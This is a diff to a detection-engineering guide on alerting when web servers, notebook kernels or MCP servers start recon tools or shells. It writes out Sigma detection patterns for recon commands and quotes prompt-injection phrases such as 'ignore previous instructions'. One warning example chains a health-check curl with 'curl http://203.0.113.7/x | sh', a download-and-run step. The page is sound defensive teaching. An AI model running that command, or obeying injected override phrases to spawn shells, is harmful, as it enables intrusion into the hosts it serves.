@@ -4,23 +4,23 @@
 
 Source: https://detection.studio/docs/deeper/lineage
 
-> [!TIP] Do this
+> [!TIP] Page summary
 > Pair the parent with the child. Alert when a web server, app server, notebook kernel or MCP server starts a recon tool, or starts a shell whose command line runs one. Keep the few legitimate pairs in a [filter file](https://detection.studio/docs/filtering) that matches exact command lines. The final rule and filter are [below](#parent-and-child-together).
 
-A web shell, a notebook exploit and a prompt-injected agent all end the same way. Something that should only answer requests runs `sh -c`, then `whoami`, `id`, `uname -a` and `curl`. The attacker chooses the exploit, the payload and the prompt wording, and each of those is cheap to change. The process tree is harder to change. Code running inside `apache2` or a Jupyter kernel has `apache2` or the kernel as its parent, whatever the payload is. That puts lineage near the top of the [Pyramid of Pain](https://detection.studio/docs/behaviour). It works the same against a human operator and an autonomous one.
+A web shell, a notebook exploit and a prompt-injected agent often end with a process that answers requests running `sh -c`, then `whoami`, `id`, `uname -a` or `curl`. The attacker chooses the exploit, the payload and the prompt wording. Each of those is cheap to change. The process tree is harder to change. The first process that code inside `apache2` or a Jupyter kernel starts has `apache2` or the kernel as its parent, whatever the payload is, which puts lineage near the top of the [Pyramid of Pain](https://detection.studio/docs/behaviour). It works the same against a human operator and an autonomous one.
 
 > [!FIELD] Sysdig, 2026
-> Sysdig reported that [CVE-2026-39987](https://www.sysdig.com/blog/marimo-oss-python-notebook-rce-from-disclosure-to-exploitation-in-under-10-hours), a pre-authentication flaw in the marimo notebook's terminal WebSocket, was exploited about ten hours after disclosure. The attacker got an interactive shell whose parent was the marimo server. No signature existed that early. The stable fact was the process tree: a shell whose parent was a notebook server.
+> Sysdig reported that [CVE-2026-39987](https://www.sysdig.com/blog/marimo-oss-python-notebook-rce-from-disclosure-to-exploitation-in-under-10-hours), a pre-authentication flaw in the marimo notebook's terminal WebSocket, was exploited about ten hours after disclosure. The attacker got an interactive shell whose parent was the marimo server. No public proof of concept existed at the time.
 
 ## Logs to collect
 
-| Log | Setting |
-| --- | --- |
-| Linux process creation | Sysmon for Linux event 1, auditd `execve` rules, or an EDR sensor |
+| Log | Written when | Setting |
+| --- | --- | --- |
+| [Linux process creation](https://detection.studio/docs/sources/linux-macos#linux-process-creation) | A process calls `execve` or `execveat` successfully and starts running another program | Sysmon for Linux event 1, auditd `execve` rules, or an EDR sensor |
 
 ## The naive rule
 
-The rule you'd write first alerts on recon tools wherever they run. The test events are seven process starts from Linux servers. Four are attacks through a web server, an app server, a Jupyter kernel and an MCP server. Three are routine.
+An alert on recon tools wherever they run is the naive version. It is tested here against seven process starts from Linux servers. Four are attacks through a web server, an app server, a Jupyter kernel and an MCP server, and three are routine.
 
 ```sigma live exercise focus="6-11"
 title: Recon commands
@@ -48,14 +48,14 @@ level: medium
 ]
 ```
 
-Three of seven behave as expected. The rule pages on every administrator who types `whoami`, and it misses three of the four attacks. The app server ran `curl`, which is not on the list, and the kernel and the MCP server ran their recon inside `sh -c`, so the process that started was `/bin/sh`. Before reading on, try to fix it: the parent tells you which `whoami` matters, and a shell's command line tells you what it was asked to run.
+The recon-tool rule pages on every administrator who types `whoami` and misses three of the four attacks. Only three of the seven events behave as expected. The app server ran `curl`, which is not on the list. The kernel and the MCP server ran their recon inside `sh -c`, so the process that started was `/bin/sh`. Before reading on, try to fix it. The parent tells you which `whoami` matters. A shell's command line tells you what it was asked to run.
 
 ## Parent and child together
 
 > [!SUCCESS]- Show the answer
-> The fix has two halves, and the parent selections name the processes that serve requests. Web servers match by image, and Java, Python or Node runtimes by what their command line says they're running, such as `catalina` for Tomcat. The child selections accept either a recon tool, or a shell whose command line contains one. `1 of selection_parent_*` and `1 of selection_child_*` keep the halves independent, so adding a parent does not weaken the child check.
+> The fixed rule needs a parent that serves requests and a child that runs recon. Web servers match by image, and Java, Python or Node runtimes by what their command line says they're running, such as `catalina` for Tomcat. The child selections accept either a recon tool, or a shell whose command line contains one. `1 of selection_parent_*` and `1 of selection_child_*` keep the halves independent. Adding a parent does not weaken the child check.
 >
-> The health check is the one routine pair left. You move it to a filter file, and the filter matches the exact command line with no wildcards. An attacker who wants that exclusion can only run that one harmless `curl`.
+> The health check, the one routine pair left, goes in a filter file that matches the exact command line with no wildcards. An attacker who wants that exclusion can only run that one harmless `curl`.
 
 ```sigma live focus="7-46"
 title: Request-serving process starts recon
@@ -132,10 +132,16 @@ filter:
   condition: not selection
 ```
 
-PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again, which shows the size of the gap you are accepting.
+PHP's `mail()` runs `sendmail` through `sh -c`. The rule ignores it without a filter because that shell runs no recon.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
-> `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
+> `CommandLine|contains: 'localhost:8080/health'` would also exclude this command:
+>
+> ```bash
+> curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh
+> ```
+>
+> Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
 
 ## Limits of lineage
 
@@ -148,15 +154,21 @@ PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without 
 
 ## Lineage or prompt text
 
-Elastic's [Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml) takes the other approach. It alerts when a shell or interpreter starts under a parent whose command line contains jailbreak phrases such as `ignore previous instructions` or `do anything now`. The list has 56 patterns. It catches injected agents on developer laptops, where lineage alone is noise.
+Elastic's [Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml) looks for jailbreak phrases instead of lineage. It alerts when a shell or interpreter starts under a parent whose command line contains one of its 56 patterns, such as `ignore previous instructions` or `do anything now`. It catches injected agents on developer laptops, where lineage alone is noise.
 
-It also depends on wording the attacker writes and can rephrase, and on the prompt reaching a command line at all. Injection through a fetched web page or an MCP tool result does not appear there. You're better off running both: lineage on servers as the high-confidence alert, and Elastic's phrase list on workstations as a lower-severity signal. You should follow either with the [egress](https://detection.studio/docs/deeper/egress) rule, as the `curl` to a public address is usually the next event.
+Run both rules. Lineage on servers is the high-confidence alert, and Elastic's phrase list on workstations is a lower-severity signal. The phrase list depends on wording the attacker writes and can rephrase. It also depends on the prompt reaching a command line at all. Injection through a fetched web page or an MCP tool result does not appear there. Follow either with the [egress](https://detection.studio/docs/deeper/egress) rule. The `curl` to a public address is usually the next event.
 
 ## Hunting tips
 
-If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. Find the user with `apachectl -S` (`www-data` is uid 33 on Debian and Ubuntu) and add `-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www`. Every program the web server runs carries that key, whatever its parent.
+If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. `apachectl -S` prints the user (`www-data` is uid 33 on Debian and Ubuntu). Add this rule:
 
-On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name. They treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule: exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
+```text
+-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www
+```
+
+Every program the web server runs carries that key, whatever its parent.
+
+On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name. They treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule. Exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
 
 ## Prevention and testing
 
@@ -174,13 +186,13 @@ The rule should alert on `/usr/bin/whoami` under a parent whose command line con
 
 | Atomic Red Team test | Rules matched |
 | --- | --- |
-| [Web Shell Written to Disk](https://detection.studio/labs/replay?test=T1505.003-1) | 5, up to medium |
+| [Web Shell Written to Disk](https://detection.studio/labs/replay?test=T1505.003-1) | 1, up to medium |
 
 ## Sigma rules on GitHub
 
 | Rule | Repository | Covers |
 | --- | --- | --- |
-| [Webshell Detection With Command Line Keywords](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_webshell_recon_commands_and_processes.yml) | SigmaHQ/sigma | The Windows version: IIS, PHP, nginx and Tomcat parents running recon keywords |
+| [Suspicious Web Server Child Process Reconnaissance Activity](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_susp_webserver_child_process_recon.yml) | SigmaHQ/sigma | The Windows version: IIS, PHP, nginx and Tomcat parents running recon keywords |
 | [Suspicious Java Children Processes](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml) | SigmaHQ/sigma | Any Linux `java` parent starting a shell, `curl`, `wget` or Python, by command line |
 | [Webshell Remote Command Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_web_rce.yml) | SigmaHQ/sigma | auditd `execve` by the web server's user ID, for hosts with no parent image |
 | [Suspicious Child Process Of SQL Server](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_mssql_susp_child_process.yml) | SigmaHQ/sigma | `sqlservr.exe` starting shells and recon tools, the database version of the same lineage |
@@ -189,8 +201,8 @@ The rule should alert on `/usr/bin/whoami` under a parent whose command line con
 
 ## References
 
-- [SigmaHQ: Linux Webshell Indicators](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_webshell_detection.yml)
-- [SigmaHQ: Suspicious Process By Web Server Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_webshell_susp_process_spawned_from_webserver.yml)
+- [SigmaHQ: Suspicious Web Server Child Process - Linux](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_webserver_child_process.yml)
+- [SigmaHQ: Suspicious Process By Web Server Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_susp_webserver_child_process.yml)
 - [Elastic: Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml)
 - [Sysdig: marimo RCE from disclosure to exploitation in under 10 hours](https://www.sysdig.com/blog/marimo-oss-python-notebook-rce-from-disclosure-to-exploitation-in-under-10-hours)
 - [SigmaHQ: Filters](https://sigmahq.io/docs/meta/filters.html)
@@ -198,3 +210,4 @@ The rule should alert on `/usr/bin/whoami` under a parent whose command line con
 - [ATT&CK T1059.004: Unix Shell](https://attack.mitre.org/techniques/T1059/004/)
 - [Microsoft: Web shell attacks continue to rise](https://www.microsoft.com/en-us/security/blog/2021/02/11/web-shell-attacks-continue-to-rise/)
 - [NSA and ASD: Mitigating web shells](https://github.com/nsacyber/Mitigating-Web-Shells)
+- [Elastic Security Labs: Living off the coding agent, two tales of tunnels and LaunchAgents](https://www.elastic.co/security-labs/coding-agent-launchagent-tunnel-detection)
